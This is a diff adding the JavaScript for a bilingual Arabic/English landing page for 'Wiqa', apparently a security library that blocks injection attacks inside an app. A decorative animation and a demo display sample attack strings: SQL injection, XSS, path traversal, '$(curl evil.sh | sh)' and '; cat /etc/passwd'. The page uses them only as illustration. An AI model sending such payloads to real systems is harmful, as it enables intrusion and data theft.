+     Fastify:"$ npm install wiqa\n\nconst wiqa = require('wiqa');  // first line of the app\n\nawait fastify.register(wiqa.fastify({ mode: 'monitor' }));\n// when you trust it: mode: 'block'",
+     NestJS:"$ npm install wiqa\n\nconst wiqa = require('wiqa');  // first line of main.ts\n\n@Module({ imports: [wiqa.nestModule({ mode: 'monitor' })] })\n// when you trust it: mode: 'block'",
+     'Next.js':"$ npm install wiqa\n\n// app/api/orders/route.js\nconst wiqa = require('wiqa');\n\nexport const POST = wiqa.fetch(handler, { mode: 'monitor' });"}};
+
+/* ---------- i18n ---------- */
+function setLang(l){
+  lang=l;const h=document.documentElement;h.lang=l;h.dir=l==='ar'?'rtl':'ltr';document.title=l==='ar'?AR_TITLE:EN_TITLE;
+  document.querySelectorAll('[data-en]').forEach(el=>{if(!('ar' in el.dataset))el.dataset.ar=el.innerHTML;el.innerHTML=l==='en'?el.dataset.en:el.dataset.ar});
+  $('lang').textContent=l==='ar'?'English':'العربية';
+  try{localStorage.setItem('wiqa-lang',l)}catch(_){}
+  hooks.forEach(f=>f());
+}
+$('lang').onclick=()=>setLang(lang==='ar'?'en':'ar');
+
+/* ---------- header ---------- */
+(()=>{
+  const top=$('top'),b=$('burger'),pg=$('prog');
+  b.onclick=()=>{const o=top.classList.toggle('open');b.setAttribute('aria-expanded',o)};
+  document.querySelectorAll('#mnav a').forEach(a=>a.addEventListener('click',()=>{top.classList.remove('open');b.setAttribute('aria-expanded',false)}));
+  const ids=['why','catalog','accuracy','start','report','faq'],links=[...document.querySelectorAll('.links a')];let tk=false;
+  function on(){tk=false;const h=document.documentElement.scrollHeight-innerHeight;pg.style.width=(h>0?scrollY/h*100:0)+'%';
+    let cur=null;ids.forEach(i=>{const e=$(i);if(e&&e.getBoundingClientRect().top<=140)cur=i});links.forEach(a=>a.setAttribute('aria-current',a.getAttribute('href')==='#'+cur))}
+  addEventListener('scroll',()=>{if(!tk){tk=true;requestAnimationFrame(on)}},{passive:true});on();
+})();
+
+/* ---------- hero inspector ---------- */
+(()=>{
+  const pk=$('pick');let tm=[],user=false,cur=0;
+  const NL=[['الطلب','الكود بتاعك','وِقاء','الداتابيز'],['Request','Your code','Wiqa','Database']];
+  A.forEach((d,i)=>{const b=document.createElement('button');b.role='tab';b.onclick=()=>{user=true;go(i)};pk.appendChild(b)});
+  function labels(){[...pk.children].forEach((b,i)=>b.innerHTML='<span class="id">'+A[i].id+'</span><span class="tt">'+T(A[i].t)+'</span><span class="tg">'+A[i].tag+'</span>');
+    $('l1').textContent=lang==='ar'?'اللي اتبعت':'What was sent';$('l2').textContent=lang==='ar'?'اللي كان هيتنفذ':'About to run';$('l3').textContent=lang==='ar'?"قرار وِقاء":"Wiqa's call";}
+  function go(i,quick){
+    tm.forEach(clearTimeout);tm=[];cur=i;const d=A[i],ar=lang==='ar';labels();
+    [...pk.children].forEach((b,j)=>b.setAttribute('aria-selected',j===i));
+    $('ttl').innerHTML=T(d.t)+'<small>'+d.id+' · '+d.tag+'</small>';
+    const p=$('pill');p.className='pill scan';p.textContent=ar?'جاري الفحص…':'Checking…';
+    NL[ar?0:1].forEach((n,k)=>{const e=$('n'+(k+1));e.className='nd';e.querySelector('span').textContent=n});$('n4').dataset.nr=ar?'ما وصلش':'never reached';
+    ['s1','s2','s3'].forEach(s=>$(s).classList.remove('on'));
+    const dot=$('dot');dot.className='dot';void dot.offsetWidth;
+    $('sent').textContent=d.sent;$('run').innerHTML=esc(d.run).replace(esc(d.hl),'<mark>'+esc(d.hl)+'</mark>');
+    $('why').textContent=T(d.why);$('fix').innerHTML=T(d.fix);
+    $('pdec').textContent=ar?'اتقفلت · 403':'Blocked · 403';$('ref').textContent='ref '+d.ref;
+    $('log').innerHTML='<b>BLOCK</b> '+d.log+' ref='+d.ref;
+    const t=(f,ms)=>tm.push(setTimeout(f,quick?0:ms));
+    t(()=>{$('n1').classList.add('on');$('n2').classList.add('on');dot.classList.add('go')},250);
+    t(()=>{$('n3').classList.add('block');$('n4').classList.add('never');p.className='pill good';p.textContent=ar?'اتقفلت قبل التنفيذ':'Blocked before it ran'},1450);
+    t(()=>$('s1').classList.add('on'),1700);t(()=>$('s2').classList.add('on'),2150);t(()=>$('s3').classList.add('on'),2700);
+    if(!user)tm.push(setTimeout(()=>go((i+1)%A.length),9000));
+  }
+  go(0);hooks.push(()=>go(cur,true));
+})();
+
+/* ---------- copy + install tabs ---------- */
+document.querySelectorAll('.cmdbar .seg button').forEach(b=>b.onclick=()=>{document.querySelectorAll('.cmdbar .seg button').forEach(x=>x.setAttribute('aria-selected',x===b));$('cmd').textContent=b.dataset.c});
+async function copyTxt(txt,btn){try{await navigator.clipboard.writeText(txt);btn.classList.add('ok');setTimeout(()=>btn.classList.remove('ok'),1400)}catch(_){}}
+document.querySelectorAll('[data-copy]').forEach(b=>b.onclick=()=>copyTxt(document.querySelector(b.dataset.copy).textContent,b));
+
+/* ---------- marquee ---------- */
+(()=>{
+  const A1=[['Python','#3776ab'],['FastAPI','#05998b'],['Flask','#9aa5b8'],['Django','#44b78b'],['SQLAlchemy','#d71f00'],['PostgreSQL','#4f86c6'],['MySQL','#e48e00'],['SQLite','#5ba4d8'],['Next.js','#e8ecf3']];
+  const B=[['Node.js','#5fa04e'],['Express','#c9d1e0'],['Fastify','#e8ecf3'],['NestJS','#e0234e'],['Koa','#9aa5b8'],['Hono','#ff6a00'],['Mongoose','#c0392b'],['Sequelize','#52b0e7'],['MongoDB','#47a248']];
+  const fill=(el,arr)=>{const h=arr.map(([n,c])=>'<span class="t" style="--c:'+c+'"><i></i>'+n+'</span>').join('');el.innerHTML=h+h+h+h};
+  fill($('mq1'),A1.concat(B));fill($('mq2'),B.concat(A1));
+})();
+
+/* ---------- metrics ---------- */
+(()=>{
+  const els=document.querySelectorAll('.metrics b');
+  new IntersectionObserver((e,o)=>{if(!e[0].isIntersecting)return;o.disconnect();
+    els.forEach(el=>{const to=+el.dataset.n,st=performance.now();if(reduce||to===0){el.textContent=to;return}
+      (function tick(n){const p=Math.min((n-st)/1300,1);el.textContent=Math.round(to*(1-Math.pow(1-p,3)));if(p<1)requestAnimationFrame(tick)})(st)})},{threshold:.4}).observe(document.querySelector('.metrics'));
+})();
+
+/* ---------- WHY lab ---------- */
+(()=>{
+  const R={
+   'out-normal':{rq:"name=O'Brien",sql:['— الطلب اتوقف قبل ما يوصل —','— stopped before it arrived —'],stop:1,good:false,t:['عميل حقيقي اتوقف غلط','A real customer was blocked'],p:["بتشوف اسم زي O'Brien فيه علامة تنصيص، فممكن توقفه.","It sees a name like O'Brien with a quote in it, and may block it."]},
+   'out-attack':{rq:'id=1 OR 1=1',sql:['SELECT * FROM users WHERE id = 1 OR 1=1','SELECT * FROM users WHERE id = 1 OR 1=1'],stop:4,good:false,t:['الهجمة وصلت للداتابيز','The attack reached the database'],p:['هجمة شكلها عادي: بتعدّي الحماية اللي برا.','It looks ordinary, so it gets past the outside wall.']},
+   'in-normal':{rq:"name=O'Brien",sql:['WHERE name = :name    -- "O\'Brien"','WHERE name = :name    -- "O\'Brien"'],stop:4,good:true,t:['عدّى من غير ما حد يحس','It passed and nobody noticed'],p:['parameter عادي: يعدّي من غير ما حد يحس.','An ordinary parameter: it passes and nobody notices.']},
+   'in-attack':{rq:'id=1 OR 1=1',sql:['WHERE id = 1 OR 1=1    ← شكل الأمر اتغيّر','WHERE id = 1 OR 1=1    ← the command changed shape'],stop:3,good:true,t:['اتقفلت قبل التنفيذ','Blocked before it ran'],p:['بتقف عند وِقاء قبل ما الأمر يتنفذ.','It stops at Wiqa before the command runs.']}};
+  const FN=[['الإنترنت','The internet'],['حماية من برا','Outside wall'],['الكود بتاعك','Your code'],['وِقاء','Wiqa'],['الداتابيز','Database']];
+  const pkt=$('pkt'),gO=$('gOut'),gI=$('gIn'),fns=[...document.querySelectorAll('#flow .fn')];let mode='in',req='normal',tm=[];
+  const pos=i=>'calc(22px + (100% - 44px)*'+(0.1+0.2*i)+' - 7px)';
+  function run(){
+    tm.forEach(clearTimeout);tm=[];const r=R[mode+'-'+req];
+    FN.forEach((f,i)=>$('f'+i).textContent=T(f));$('appl').textContent=lang==='ar'?'جوه تطبيقك':'Inside your app';
+    fns.forEach(f=>f.classList.remove('st-good','st-bad'));
+    gO.classList.toggle('off',mode==='in');gI.classList.toggle('off',mode==='out');gO.classList.toggle('act',mode==='out');gI.classList.toggle('act',mode==='in');
+    pkt.classList.toggle('atk',req==='attack');
+    pkt.style.transition='none';pkt.style.insetInlineStart=pos(0);void pkt.offsetWidth;
+    $('rq').textContent=r.rq;$('rs').textContent='…';$('vt').textContent='';$('vp').textContent='';$('vd').className='vd';
+    const dur=reduce?0:r.stop*380;pkt.style.transition='inset-inline-start '+dur+'ms linear';pkt.style.insetInlineStart=pos(r.stop);
+    tm.push(setTimeout(()=>{const n=fns[r.stop];n.classList.add(r.stop===4?(req==='attack'?'st-bad':'st-good'):(r.good?'st-good':'st-bad'));
+      $('rs').textContent=T(r.sql);$('vt').textContent=T(r.t);$('vp').textContent=T(r.p);$('vd').className='vd '+(r.good?'good':'bad')},dur+60));
+  }
+  function bind(id,cb){const g=$(id);g.querySelectorAll('button').forEach(b=>b.onclick=()=>{g.querySelectorAll('button').forEach(x=>x.setAttribute('aria-selected',x===b));cb(b.dataset.v);run()})}
+  bind('gMode',v=>mode=v);bind('gReq',v=>req=v);
+  let started=false;new IntersectionObserver((e,o)=>{if(e[0].isIntersecting&&!started){started=true;run();o.disconnect()}},{threshold:.35}).observe($('flow'));
+  FN.forEach((f,i)=>$('f'+i).textContent=f[0]);$('appl').textContent='جوه تطبيقك';
+  hooks.push(()=>{if(started)run();else{FN.forEach((f,i)=>$('f'+i).textContent=T(f));$('appl').textContent=lang==='ar'?'جوه تطبيقك':'Inside your app'}});
+})();
+
+/* ---------- catalog ---------- */
+(()=>{
+  const g=$('vgrid');let flt='all';
+  function render(){
+    const ar=lang==='ar';let n=0;
+    g.innerHTML=V.filter(v=>flt==='all'||v[0]===flt).map(v=>{n++;return '<a class="vc '+v[0]+'" href="https://wiqa.shift-agency.net/vulnerabilities.html#'+v[1].toLowerCase()+'" target="_blank" rel="noopener"><span class="b">'+v[1]+'</span><div><h3>'+(ar?v[2]:v[3])+'</h3><small>'+(ar?v[3]:v[2])+'</small></div><span class="ar" aria-hidden="true">'+(ar?'←':'→')+'</span></a>'}).join('');
+    $('vn').textContent=n+' / '+V.length;
+  }
+  document.querySelectorAll('#chips button').forEach(b=>b.onclick=()=>{document.querySelectorAll('#chips button').forEach(x=>x.setAttribute('aria-pressed',x===b));flt=b.dataset.f;render()});
+  render();hooks.push(render);
+})();
+
+/* ---------- accuracy ---------- */
+(()=>{
+  const t=$('tbl'),max=68967;let seen=false;
+  function render(){
+    const ar=lang==='ar';
+    t.innerHTML='<div class="hd"><span>'+(ar?'المصدر':'Source')+'</span><span>'+(ar?'كل نص عدّى على كل الفحوصات · v0.10.0':'Every text through every check · v0.10.0')+'</span></div>'+
+     BN.map(r=>'<div class="tr"><div><h4>'+(ar?r[0]:r[1])+'</h4><small>'+(ar?r[1]:r[0])+' · '+(ar?r[2]:r[3])+'</small></div><div class="bar"><i data-w="'+Math.max(4,Math.sqrt(r[4]/max)*100)+'" style="'+(seen?'width:'+Math.max(4,Math.sqrt(r[4]/max)*100)+'%':'')+'"></i></div><div class="num">'+r[4].toLocaleString('en-US')+'<em>'+(ar?'اتوقف غلط: 0':'wrongly stopped: 0')+'</em></div></div>').join('')+
+     '<div class="tr tot"><div><h4>'+(ar?'الإجمالي':'Total')+'</h4></div><div></div><div class="num">84,344<em>'+(ar?'اتوقف غلط: 0':'wrongly stopped: 0')+'</em></div></div>';
+  }
+  render();hooks.push(render);
+  new IntersectionObserver((e,o)=>{if(!e[0].isIntersecting)return;o.disconnect();seen=true;
+    t.querySelectorAll('.bar i').forEach((i,k)=>setTimeout(()=>i.style.width=i.dataset.w+'%',k*90));
+    const el=$('tot'),to=84344,st=performance.now();if(reduce){el.textContent='84,344'}else{(function tick(n){const p=Math.min((n-st)/1400,1);el.textContent=Math.round(to*(1-Math.pow(1-p,3))).toLocaleString('en-US');if(p<1)requestAnimationFrame(tick)})(st)}},{threshold:.3}).observe(t);
+})();
+
+/* ---------- start tabs ---------- */
+(()=>{
+  let L='py',F='FastAPI';
+  function hl(src){return src.split('\n').map(l=>{if(l.startsWith('$'))return '<span class="p">$</span>'+esc(l.slice(1));let out='',last=0,m;const re=/(\/\/.*|#.*)|("[^"]*"|'[^']*')|\b(from|import|const|await|export|require)\b/g;
+    while((m=re.exec(l))){out+=esc(l.slice(last,m.index));out+=m[1]?'<span class="c">'+esc(m[0])+'</span>':m[2]?'<span class="s">'+esc(m[0])+'</span>':'<span class="k">'+m[0]+'</span>';last=re.lastIndex}return out+esc(l.slice(last))}).join('\n')}
+  function draw(){const names=Object.keys(SN[L]);if(!SN[L][F])F=names[0];
+    $('fw').innerHTML=names.map(n=>'<button role="tab" aria-selected="'+(n===F)+'" data-f="'+n+'">'+n+'</button>').join('');
+    $('fw').querySelectorAll('button').forEach(b=>b.onclick=()=>{F=b.dataset.f;draw()});$('tp').innerHTML=hl(SN[L][F])}
+  document.querySelectorAll('#tt button').forEach(b=>b.onclick=()=>{document.querySelectorAll('#tt button').forEach(x=>x.setAttribute('aria-selected',x===b));L=b.dataset.t;draw()});
+  $('tcopy').onclick=e=>copyTxt(SN[L][F],$('tcopy'));draw();
+})();
+
+/* ---------- reveal + spotlight ---------- */
+(()=>{
+  const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){e.target.classList.add('in');io.unobserve(e.target)}}),{threshold:.12,rootMargin:'0px 0px -6% 0px'});
+  document.querySelectorAll('.rv').forEach(el=>io.observe(el));
+  document.querySelectorAll('.sp').forEach(g=>g.addEventListener('pointermove',e=>{const r=g.getBoundingClientRect();g.style.setProperty('--mx',(e.clientX-r.left)+'px');g.style.setProperty('--my',(e.clientY-r.top)+'px')}));
+})();
+
+/* ---------- code rain (hero only) ---------- */
+(()=>{
+  const cv=$('rain'),cx=cv.getContext('2d'),strip=document.querySelector('.how'),txt=document.querySelector('.copy-col'),cnt=$('cnt');
+  const S=["' OR 1=1 --  ",'{"$ne": ""}  ',"<script>steal()<\/script>  ","../../.env  ","; DROP TABLE users;--  ","UNION SELECT password FROM users  ","$(curl evil.sh | sh)  ","{{7*7}}  ","<img src=x onerror=alert(1)>  ","admin'--  ","; cat /etc/passwd  ","<svg onload=fetch(evil)>  "];
+  const CW=22,FS=13,R=Math.random;let W,H,C=[],tr,mx=-999,my=-999,n=0,last=0,vis=true;
+  function mk(x,init){const s=S[R()*S.length|0];return{x,y:init?R()*H:-R()*H*.7,v:34+R()*80,s,len:7+(R()*15|0),o:R()*40|0,hit:false}}
+  function size(){const d=Math.min(devicePixelRatio||1,2);W=innerWidth;H=Math.max(460,strip.getBoundingClientRect().top+scrollY);
+    cv.width=W*d;cv.height=H*d;cv.style.height=H+'px';cx.setTransform(d,0,0,d,0,0);
+    const r=txt.getBoundingClientRect();tr={l:r.left-30,r:r.right+30,t:r.top+scrollY-30,b:r.bottom+scrollY+30};
+    C=[];for(let x=CW/2;x<W;x+=CW)if(R()<.72)C.push(mk(x,true))}
+  function frame(t){
+    if(vis||reduce){const dt=reduce?0:Math.min((t-last)/1000,.05);last=t;cx.clearRect(0,0,W,H);cx.direction='ltr';
+      const g=cx.createLinearGradient(0,0,W,0);g.addColorStop(0,'rgba(52,211,153,0)');g.addColorStop(.5,'rgba(52,211,153,.95)');g.addColorStop(1,'rgba(52,211,153,0)');cx.fillStyle=g;cx.fillRect(0,H-2,W,2);
+      const gl=cx.createLinearGradient(0,H-90,0,H);gl.addColorStop(0,'rgba(52,211,153,0)');gl.addColorStop(1,'rgba(52,211,153,.13)');cx.fillStyle=gl;cx.fillRect(0,H-90,W,90);
+      if(mx>-500){const q=cx.createRadialGradient(mx,my,20,mx,my,115);q.addColorStop(0,'rgba(52,211,153,0)');q.addColorStop(.9,'rgba(52,211,153,.05)');q.addColorStop(1,'rgba(52,211,153,.35)');cx.fillStyle=q;cx.beginPath();cx.arc(mx,my,115,0,7);cx.fill()}
+      cx.font=FS+'px "JetBrains Mono",ui-monospace,monospace';cx.textAlign='center';
+      for(const c of C){c.y+=c.v*dt;if(!c.hit&&c.y>=H-2){c.hit=true;n++;cnt.textContent=n}
+        if(c.y-c.len*FS>H)Object.assign(c,mk(c.x,false));const inTxt=c.x>tr.l&&c.x<tr.r;
+        for(let k=0;k<c.len;k++){const y=c.y-k*FS;if(y<0||y>H-3)continue;const ch=c.s[(c.o+k)%c.s.length];if(ch===' ')continue;
+          const a=(1-k/c.len)*(inTxt&&y>tr.t&&y<tr.b?.2:.5),dx=c.x-mx,dy=y-my;
+          if(dx*dx+dy*dy<13225||H-y<30)cx.fillStyle='rgba(52,211,153,'+Math.min(1,a*1.6+.1)+')';else cx.fillStyle=k===0?'rgba(255,190,198,'+a*1.5+')':'rgba(255,84,104,'+a+')';
+          cx.fillText(ch,c.x,y)}}}
+    if(!reduce)requestAnimationFrame(frame);
+  }
+  size();requestAnimationFrame(t=>{last=t;frame(t)});
+  let rz;addEventListener('resize',()=>{clearTimeout(rz);rz=setTimeout(size,150)});
+  addEventListener('pointermove',e=>{mx=e.pageX;my=e.pageY});addEventListener('scroll',()=>{vis=scrollY<H},{passive:true});
+  document.fonts&&document.fonts.ready.then(size);hooks.push(()=>setTimeout(size,60));
+})();
+
+try{if(localStorage.getItem('wiqa-lang')==='en')setLang('en')}catch(_){}
+</script>
+</body>
+</html>
